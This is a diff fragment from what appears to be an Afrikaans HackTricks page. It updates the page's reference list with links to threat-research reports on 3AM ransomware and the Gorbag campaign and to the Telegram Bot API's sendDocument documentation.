 - [15] [Bitdefender – 3AM tref Europese skole](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [16] [Virus Bulletin - Gorbag: Orke by die grens (witskrif)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag: Orke by die grens oes intelligensie uit Oekraïne](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram Bot-API - sendDocument](https://core.telegram.org/bots/api#senddocument)
